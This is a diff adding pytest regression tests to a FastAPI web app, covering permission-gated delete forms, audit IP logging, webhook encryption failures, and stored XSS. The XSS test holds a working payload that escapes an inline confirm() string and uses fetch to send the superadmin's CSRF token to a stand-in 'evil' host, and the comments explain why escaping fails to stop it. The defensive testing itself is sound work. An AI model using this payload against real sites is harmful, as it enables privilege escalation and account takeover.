@@ -19,10 +19,15 @@
 
 from __future__ import annotations
 
+import html
+import re
+
 import pytest
 
 pytest.importorskip("fastapi")
 pytest.importorskip("httpx")
+
+from markupsafe import escape as html_escape  # noqa: E402
 
 from iims.core import auth as core_auth  # noqa: E402
 from iims.core import config as core_config  # noqa: E402
@@ -285,6 +290,36 @@ def test_only_superadmin_can_create_and_delete_project(server_client, world, ser
     assert "新项目" not in server_client.get("/projects").text
 
 
+def test_project_admin_sees_no_delete_form_but_superadmin_does(
+    server_client, world, server_admin, login
+):
+    """危险操作（删除项目）只对 ``MANAGE_PROJECTS`` 的持有者渲染——**两个方向都钉**。
+
+    - 项目管理员（对自己的项目有 ``EDIT_PROJECT``、**没有** ``MANAGE_PROJECTS``）→ 没有删除表单，
+      页面上连 ``confirm`` 都不该出现（有它就有"注入进 JS 字符串"的温床）；
+    - 超管 → 有删除表单。
+
+    **F4 说明（诚实）**：``can_manage`` 已从 ``user.is_superadmin`` 改成
+    ``rbac.Capability.MANAGE_PROJECTS in capabilities``（渲染门槛与路由门槛同源、与 ``base.html``
+    的导航口径一致）。但**今天两者等价**，且 `rbac.can()` 对全局能力一律只认超管
+    （``GLOBAL_CAPABILITIES`` 短路），所以这条用例**无法**用"改回 is_superadmin"证红——它钉的是
+    可观察行为（管理员看不到、超管看得到），F4 的结构性收益要等"第二个持有者"出现才可判别。
+    """
+    _login_as(server_client, "alice", PASSWORD)
+    alice_page = _detail(server_client, world["alpha"])
+    assert alice_page.status_code == 200
+    assert f'action="/projects/{world["alpha"]}/delete"' not in alice_page.text
+    assert "危险操作" not in alice_page.text
+    assert _confirm_arguments(alice_page.text) == []
+
+    admin, password = server_admin
+    login(admin.username, password)
+    root_page = _detail(server_client, world["alpha"])
+    assert f'action="/projects/{world["alpha"]}/delete"' in root_page.text
+    assert "危险操作" in root_page.text
+    assert _confirm_arguments(root_page.text)
+
+
 # ---------- 6. 新建表单校验：200 + 中文 ----------
 
 
@@ -378,7 +413,11 @@ def test_webhook_is_never_echoed(server_client, world):
 
 
 def test_webhook_leaves_unchanged_when_blank_and_clears_when_explicit(server_client, world):
-    """留空 = 不修改；勾「清空」= 置空（与 Task 12 的口令规则同款）。"""
+    """留空 = 不修改；勾「清空」= 置空。
+
+    **只**与口令表单共享这个"形状"；值的处理刻意不同——webhook 是 URL 所以 strip 无害，
+    口令**绝不** strip（空白可以是合法口令，见 Task 4/12）。
+    """
     slug = world["alpha"]
     _login_as(server_client, "alice", PASSWORD)
     token = _csrf(server_client)
@@ -502,7 +541,7 @@ def test_project_writes_are_audited(server_client, world, server_admin, login):
 
     conn = db.connect(paths.db_file())
     rows = conn.execute(
-        "SELECT action, project_id, detail_json FROM audit_log"
+        "SELECT action, project_id, detail_json, ip FROM audit_log"
         " WHERE action IN ('create_project','update_project','set_project_webhook','delete_project')"
     ).fetchall()
     conn.close()
@@ -510,6 +549,9 @@ def test_project_writes_are_audited(server_client, world, server_admin, login):
     for row in rows:
         # 项目作用域动作都要带 project_id；detail 里绝不出现 webhook 明文
         assert row["project_id"]
+        # ip 必须真的写进去：忘了传 ip= 时它是空串（与 web_admin_users/web_admin_grants 同一收口点）。
+        # TestClient 的对端名是 testclient；只断言"非空"会漏掉"传了但传错来源"的实现。
+        assert row["ip"] == "testclient", row["action"]
         assert WEBHOOK_URL not in row["detail_json"]
     webhook_detail = next(
         row["detail_json"] for row in rows if row["action"] == "set_project_webhook"
@@ -573,6 +615,36 @@ def test_webhook_unreadable_when_key_missing(server_client, world):
     assert WEBHOOK_URL not in detail.text
 
 
+def test_webhook_write_with_missing_key_is_200_and_not_audited(server_client, world):
+    """密钥文件缺失时**写** webhook：**200** + 中文可操作错误，且**不插审计**（没有动作发生）。
+
+    与上一条（读）配对：读降级成「密钥不可读」，写则必须响亮拒绝——
+    ``projects_dao.set_webhook_enc`` 抛 ``SecretKeyUnavailableError``，路由原地 200 重渲染，
+    **绝不**退化成写一份谁也解不开的密文（那会把"加密失败"伪装成"用户没设置"）。
+    审计在写**成功之后**才插（``audit_dao.record`` 在 return 之后），所以这里一行都不该多；
+    `db` 里的密文也必须仍是空串。评审用探针验过这个行为，本用例把它固化。
+    """
+    slug = world["alpha"]
+    _login_as(server_client, "alice", PASSWORD)
+    token = _csrf(server_client)  # 取 token 要在删密钥之前（登录链路本身用内存里的 key）
+    paths.secret_key_file().unlink()
+
+    before = _audit_actions()
+    response = server_client.post(
+        f"/projects/{slug}/webhook",
+        data={"csrf_token": token, "webhook": WEBHOOK_URL},
+        follow_redirects=False,
+    )
+    assert response.status_code == 200, "密钥缺失时写 webhook 不能 500"
+    assert "无法加密飞书 webhook" in response.text
+    assert WEBHOOK_URL not in response.text
+    assert _audit_actions() == before, "写失败就不该有审计行"
+
+    conn = db.connect(paths.db_file())
+    assert projects_dao.webhook_enc(all_scope(), conn, slug) == ""
+    conn.close()
+
+
 @pytest.mark.parametrize(
     "lookalike",
     [secretstore.NOT_SET, secretstore.KEY_UNREADABLE, secretstore.DECRYPT_FAILED],
@@ -610,3 +682,65 @@ def test_webhook_reason_is_not_confused_by_json_layout(server_client, world):
     assert detail.status_code == 200
     assert f'<span class="fail-text">{secretstore.NOT_SET}</span>' in detail.text
     assert '<span class="ok-text">已设置</span>' not in detail.text
+
+
+# ---------- 13. 项目名绝不进内联 JS 字符串（存储型 XSS → 超管提权） ----------
+
+#: 评审**实测复现**的绕过载荷（缩短版）。关键在开头的 `',` 落在 `confirm(…)` 的**实参位置**：
+#: 它把 `fetch(…)` 变成 confirm 的第二个实参——实参在调用前求值，所以真的会执行；结尾的 `//`
+#: 再把模板剩下的中文文案注释掉。`"` 与 `>` 是为覆盖 autoescape 的完整字符集：浏览器先按 HTML
+#: 解析属性、**再**解码实体、最后才把值交给 JS 引擎，所以 `&#39;` 在 JS 里就是真引号，
+#: 转义挡不住 JS 字符串逃逸。反例：`x'); alert(1); //` 落在 `return` 之后是**死代码**，不能当证据。
+XSS_PAYLOAD = (
+    "',fetch('//evil/?c='+document.querySelector('input[name=csrf_token]').value)//\"x>"
+)
+
+
+def _confirm_arguments(page_text: str) -> list[str]:
+    """页面里每个 ``confirm('…')`` 的**实参**（JS 字符串插值的落点），已按 HTML 实体解码。
+
+    ``html.unescape`` 不能省：用转义后的原文断言会**漏判**——转义恰恰是让 payload 在属性里
+    活下来、再在 JS 里变成真引号的原因。所以这里还原成 JS 引擎真正看到的字符串再比。
+    """
+    return [html.unescape(match) for match in re.findall(r"confirm\('([^']*)'\)", page_text)]
+
+
+def test_project_name_is_never_interpolated_into_inline_js(
+    server_client, world, server_admin, login
+):
+    """**存储型 XSS → 权限提升的回归**（评审实测复现，F1 修复轮）。
+
+    真实链路：项目管理员改**自己**项目名为 ``XSS_PAYLOAD`` → 超管打开该项目详情页 →
+    点「删除项目」→ payload 在**超管会话**里执行 → 读走 ``input[name=csrf_token]`` 外发 →
+    攻击者拿到超管 CSRF 就能建/删用户、改授权。链路的第一环（改名）由 ``EDIT_PROJECT`` 放行，
+    所以这是**任何项目管理员**都能种下的存储型注入，不是超管自伤。
+
+    这里不起浏览器，只钉住注入的**必要条件**：项目名不得出现在内联 ``onsubmit`` 的 JS 字符串
+    实参里。两层断言——
+    ① 页面上必须真有 ``confirm('…')``（否则删除表单没渲染，用例会空跑通过）；
+    ② 实参里不含 payload 的**任何字符**（修好的文案是纯中文，一个都不会撞）。
+    """
+    # 第一环：**项目管理员**（不是超管）改自己的项目名——证明名字是不受信输入
+    _login_as(server_client, "alice", PASSWORD)
+    renamed = server_client.post(
+        f"/projects/{world['alpha']}",
+        data={"csrf_token": _csrf(server_client), "name": XSS_PAYLOAD, "enabled": "1"},
+        follow_redirects=False,
+    )
+    assert renamed.status_code == 303
+
+    admin, password = server_admin
+    login(admin.username, password)
+    page = _detail(server_client, world["alpha"])
+    assert page.status_code == 200
+    # 删除表单仍然完好；名字照常显示在 <h1>（autoescape 后的文本位置）——可读性没丢
+    assert 'action="/projects/%s/delete"' % world["alpha"] in page.text
+    assert html_escape(XSS_PAYLOAD) in page.text
+
+    arguments = _confirm_arguments(page.text)
+    assert arguments, "详情页应渲染带 confirm 的删除表单（否则本用例空跑）"
+    for argument in arguments:
+        leaked = sorted(set(argument) & set(XSS_PAYLOAD))
+        assert not leaked, f"项目名进了内联 JS 字符串实参：{argument!r}（泄漏字符 {leaked}）"
+        # 更直白的一层：JS 字符串里出现这些字符就说明属性被"逃逸"了
+        assert not (set("'\"<>`\\") & set(argument)), repr(argument)
